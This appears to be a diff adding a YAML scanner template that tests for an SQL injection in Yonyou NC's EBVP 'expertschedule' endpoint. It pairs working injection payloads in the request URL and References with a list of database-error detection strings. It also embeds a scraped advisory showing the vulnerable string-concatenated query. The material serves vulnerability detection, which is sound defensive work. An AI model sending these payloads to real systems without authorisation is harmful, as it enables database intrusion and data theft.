@@ -1,0 +1,274 @@
+Id:
+VulnIde: 'vuln-Tss-1074-2'
+Name: '用友NC系统SQL注入漏洞安全通告'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/ebvp/expeval/expertschedule;1.jpg?pkevalset=1''+OR+1111%3d(SELECT+COUNT(*)+FROM+ALL_USERS+T1,ALL_USERS+T2,ALL_USERS+T3,ALL_USERS+T4,ALL_USERS+T5)--'
+    PostData: |-
+      HTTP/1.1
+      Host:
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】用友NC系统SQL注入漏洞安全通告
+
+
+
+
+
+  原创
+
+
+
+  WL
+
+
+
+
+
+
+
+  Rot5pider安全团队 
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+  点击上方蓝字 关注安全知识
+
+  引
+
+  言
+
+
+
+  用友NC系统SQL注入漏洞安全通告 
+
+  用友NC系统SQL注入漏洞安全通告
+
+  一、漏洞概述
+
+  漏洞编号
+
+  ：暂未分配
+
+  漏洞类型
+
+  ：SQL注入
+
+  影响组件
+
+  ：电子商务平台（EBVP模块）
+
+  危险等级
+
+  ：高危
+
+  CVSS评分
+
+  ：9.8（CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H）
+
+  二、漏洞详情
+
+  1. 漏洞成因
+
+  通过
+
+  /ebvp/expeval/expertschedule;1.jpg
+
+  接口传递可控参数
+
+  pkevalset
+
+  时，后端代码未对输入进行有效过滤，导致攻击者可构造恶意SQL语句实现任意数据查询。 下图为用友NC漏洞预警（发现24年的老洞了（资产几乎打补丁了），闲着没事分析下）
+
+  关键代码路径
+
+  ：
+
+  // EvalScheduleController.java
+
+  public
+
+  String 
+
+  expertschedule
+
+  (@RequestParam String pkevalset)
+
+
+
+  {
+
+
+
+  return
+
+  evalScheduleService.getEvalSetScheInfoByPk(pkevalset);
+
+  }
+
+  // EvalScheduleQueryServiceImpl.java
+
+  public
+
+  List
+
+
+  getEvalSetScheInfoByPk
+
+  (String pk)
+
+
+
+  {
+
+
+
+  return
+
+  iEvalSetWsQueryService.getEvalSetScheInfoByPk(pk); 
+
+  // 未过滤直接传参
+
+  }
+
+  // MDBaseDAO.java
+
+  public
+
+  List
+
+
+  queryBillsImp
+
+  (String whereCondStr)
+
+
+
+  {
+
+  String sql = 
+
+  "SELECT * FROM eval_schedule WHERE pk = '"
+
+  + whereCondStr + 
+
+  "'"
+
+  ; 
+
+  // 直接拼接
+
+
+
+  return
+
+  mdbaseDao.retrieveByClouse(sql); 
+
+  // 执行SQL
+
+  }
+
+  2. 技术细节
+
+  注入点分析
+
+  ：
+
+  pkevalset
+
+  参数在5层方法调用后被拼接入SQL语句. 根据漏洞预警定位到具体路由，简单看下Ebvp业务下的过滤器 
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-48978）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://target/ebvp/expeval/expertschedule;1.jpg?pkevalset=1%27+OR+1%3D1--'
+PocType: yaml
+PocNum: 1
+Hash: ""
